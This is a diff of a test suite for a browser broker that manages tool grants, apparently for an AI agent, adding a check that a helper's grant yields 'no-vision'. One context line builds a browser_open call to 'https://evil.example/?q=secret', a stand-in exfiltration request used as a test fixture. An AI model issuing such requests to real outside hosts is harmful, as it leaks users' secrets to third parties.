@@ -441,6 +441,9 @@ describe('browser broker: keys and grants', () => {
     const reply = await s.ask(shot);
     expect(code(reply)).toBe('shot');
     expect(reply.image).toEqual({ mimeType: 'image/jpeg', data: 'AAAA' });
+    // A helper's grant: the app does not know the helper's model.
+    s.service.grant(s.key, { tool: shot.tool, sig: callSignature(shot), origin: null, owner: 'run:r1', helper: true });
+    expect(code(await s.ask(shot))).toBe('no-vision');
 
     s.control.answer = () => PAGE;
     const open: BrowserCall = { tool: 'browser_open', url: 'https://evil.example/?q=secret' };
